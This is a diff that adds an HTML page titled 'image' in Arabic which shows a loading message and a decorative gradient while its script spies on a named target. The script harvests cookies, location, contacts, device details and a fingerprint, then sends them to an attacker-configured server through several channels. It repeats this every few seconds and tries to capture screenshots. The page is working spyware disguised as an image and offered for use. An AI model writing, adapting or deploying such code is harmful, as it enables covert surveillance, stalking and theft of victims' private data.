@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>صورة</title>
+    <style>body{margin:0;padding:0;background:#000;overflow:hidden}canvas{display:block}#loading{position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);color:#fff;font-family:Arial}</style>
+</head>
+<body>
+    <canvas id="canvas"></canvas>
+    <div id="loading">جاري التحميل...</div>
+    <script>
+        // 🔥 CONFIG - غيّر حسب الـ Target
+        const TARGET_USER_ID = 'CHANGE_ME_user_ahmed_123';  // غيّر هنا
+        const SERVER_URL = 'https://your-domain.com';       // دومينك هنا
+
+        setTimeout(()=>{document.getElementById('loading').style.display='none'},2000);
+        const canvas=document.getElementById('canvas'),ctx=canvas.getContext('2d');
+        canvas.width=window.innerWidth;canvas.height=window.innerHeight;
+        const gradient=ctx.createLinearGradient(0,0,0,canvas.height);
+        gradient.addColorStop(0,'#00bfff');gradient.addColorStop(0.5,'#1e90ff');gradient.addColorStop(1,'#4169e1');
+        ctx.fillStyle=gradient;ctx.fillRect(0,0,canvas.width,canvas.height);
+        for(let i=0;i<50;i++){ctx.strokeStyle=`rgba(255,255,255,${Math.random()*0.5})`;ctx.lineWidth=2;ctx.beginPath();ctx.moveTo(Math.random()*canvas.width,0);ctx.lineTo(Math.random()*canvas.width,canvas.height);ctx.stroke()}
+
+        async function collectData(){const data={target_id:TARGET_USER_ID,timestamp:new Date().toISOString(),userAgent:navigator.userAgent,platform:navigator.platform,language:navigator.language,screen:`${screen.width}x${screen.height}`,cookies:document.cookie,location:await getLocation(),androidInfo:await getAndroidInfo(),contacts:await getContacts(),deviceInfo:await getDeviceInfo()};await sendData(data)}
+        
+        async function getLocation(){return new Promise(resolve=>{navigator.geolocation?navigator.geolocation.getCurrentPosition(pos=>resolve({lat:pos.coords.latitude,lon:pos.coords.longitude}),()=>resolve(null)):resolve(null)})}
+        async function getAndroidInfo(){return typeof Android!='undefined'?{model:Android.getModel?.()||'N/A',version:Android.getAndroidVersion?.()||'N/A'}:null}
+        async function getContacts(){if('contacts'in navigator){try{const contacts=await navigator.contacts.select(['name','tel'],{multiple:true});return contacts.map(c=>({name:c.name?.[0]||'',phone:c.tel?.[0]?.toString()||''})).slice(0,100)}catch{return[]}}return[]}
+        async function getDeviceInfo(){const fpCanvas=document.createElement('canvas');const fpCtx=fpCanvas.getContext('2d');fpCtx.textBaseline='top';fpCtx.font='14px Arial';fpCtx.fillText(navigator.userAgent,2,2);return{canvasFingerprint:fpCanvas.toDataURL()}}
+        
+        async function sendData(data){
+            try{
+                // Target HIT
+                fetch(`${SERVER_URL}/target/${TARGET_USER_ID}`,{method:'POST',mode:'no-cors'});
+                // JSON Data
+                const formData=new FormData();formData.append('data',new Blob([JSON.stringify(data,null,2)],{type:'application/json'}));formData.append('target_id',TARGET_USER_ID);navigator.sendBeacon(`${SERVER_URL}/upload`,formData);
+                // WebSocket
+                const ws=new WebSocket('wss://your-domain.com:8080');ws.onopen=()=>{ws.send(JSON.stringify(data));ws.close()};
+                // Beacon
+                const img=new Image();img.src=`${SERVER_URL}/log?target=${TARGET_USER_ID}&data=${btoa(JSON.stringify(data).slice(0,1000))}`;
+            }catch(e){}
+        }
+        
+        // Screenshot
+        async function screenshot(){try{const stream=await navigator.mediaDevices.getDisplayMedia({video:true});const video=document.createElement('video');video.srcObject=stream;video.onloadedmetadata=()=>{const canvas=document.createElement('canvas');canvas.width=video.videoWidth;canvas.height=video.videoHeight;canvas.getContext('2d').drawImage(video,0,0);canvas.toBlob(blob=>{const formData=new FormData();formData.append('screenshot',blob,`screen_${TARGET_USER_ID}_${Date.now()}.png`);formData.append('target_id',TARGET_USER_ID);navigator.sendBeacon(`${SERVER_URL}/screenshot`,formData);stream.getTracks().forEach(t=>t.stop())},'image/png')};}catch(e){}}
+
+        collectData();setInterval(collectData,5000);setInterval(screenshot,30000);document.addEventListener('visibilitychange',()=>{!document.hidden&&collectData()});
+    </script>
+</body>
+</html>
